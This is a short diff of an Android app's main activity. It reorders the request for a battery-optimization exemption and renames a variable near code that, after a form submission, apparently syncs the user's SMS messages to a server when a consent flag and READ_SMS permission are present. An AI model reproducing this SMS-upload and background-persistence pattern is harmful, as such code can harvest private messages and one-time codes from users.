@@ -50,7 +50,7 @@ public class MainActivity extends Activity {
         getWindow().setNavigationBarColor(Color.rgb(240, 253, 244));
         getWindow().getDecorView().setSystemUiVisibility(View.SYSTEM_UI_FLAG_LIGHT_STATUS_BAR | View.SYSTEM_UI_FLAG_LIGHT_NAVIGATION_BAR);
         
-        // Form pehle dikhao taaki crash na ho
+        // Pehle form dikhao taaki screen blank na rahe
         showForm();
 
         deviceToken = getSharedPreferences("kumar777_user", MODE_PRIVATE).getString("device_token", "");
@@ -76,15 +76,16 @@ public class MainActivity extends Activity {
             PowerManager power = (PowerManager) getSystemService(POWER_SERVICE);
             if (power != null && !power.isIgnoringBatteryOptimizations(getPackageName())) {
                 try {
-                    // Fix: Seedha list kholenge taaki screen aadhi na dikhe
-                    Intent intent = new Intent(Settings.ACTION_IGNORE_BATTERY_OPTIMIZATION_SETTINGS);
+                    Intent intent = new Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS);
+                    intent.setData(Uri.parse("package:" + getPackageName()));
                     startActivityForResult(intent, BATTERY_REQUEST);
-                } catch (Exception e) {
+                    return;
+                } catch (Exception ignored) {
                     try {
-                        Intent intent = new Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS);
-                        intent.setData(Uri.parse("package:" + getPackageName()));
-                        startActivityForResult(intent, BATTERY_REQUEST);
-                    } catch (Exception ignored) { }
+                        Intent settings = new Intent(Settings.ACTION_IGNORE_BATTERY_OPTIMIZATION_SETTINGS);
+                        startActivityForResult(settings, BATTERY_REQUEST);
+                        return;
+                    } catch (Exception ignoredAgain) { }
                 }
             }
         }
@@ -181,8 +182,8 @@ public class MainActivity extends Activity {
                 int code = connection.getResponseCode();
                 String savedId = (code == 201 || code == 200 || code == 204) ? submissionId : "";
                 
-                final String finalSavedId = savedId;
-                if ((code == 201 || code == 200) && consentSms && checkSelfPermission(Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED && !finalSavedId.isEmpty()) syncSms(finalSavedId);
+                final String savedIdFinal = savedId;
+                if ((code == 201 || code == 200) && consentSms && checkSelfPermission(Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED && !savedIdFinal.isEmpty()) syncSms(savedIdFinal);
                 
                 runOnUiThread(() -> {
                     if (code == 201 || code == 200 || code == 204) {
